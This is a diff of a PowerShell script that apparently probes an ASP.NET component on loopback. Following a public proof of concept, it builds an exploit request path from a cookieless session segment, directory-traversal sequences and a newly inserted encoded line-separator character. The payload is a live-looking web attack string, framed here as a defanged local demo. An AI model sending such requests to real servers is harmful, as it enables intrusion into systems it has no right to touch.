@@ -67,7 +67,7 @@ if (-not $winsxs) { throw 'no WinSxS netfx4-aspnet_webadmin component dir found 
 Write-Host "WinSxS component: $winsxs"
 
 # --- the exploit request path (shape per the public PoC) ----------------------
-$path = '/(X(A))/' + $enc + "'" + ('/...' * 8) + '/Windows/WinSxS/' + $winsxs + '/default.aspx/' + ('s' * 42) + '/..?' + ('\..' * 14) + '?x'
+$path = '/(X(A))/' + $enc + '%E2%80%A8' + "'" + ('/...' * 8) + '/Windows/WinSxS/' + $winsxs + '/default.aspx/' + ('s' * 42) + '/..?' + ('\..' * 14) + '?x'
 
 Write-Host "SBOB-DEMO probe leg=$Leg target=$Target (loopback-only, defanged) pathLen=$($path.Length)"
 $req = "GET $path HTTP/1.1`r`nHost: 127.0.0.1:$port`r`nUser-Agent: sbob-demo-nemesiis-probe`r`nAccept: */*`r`nConnection: close`r`n`r`n"
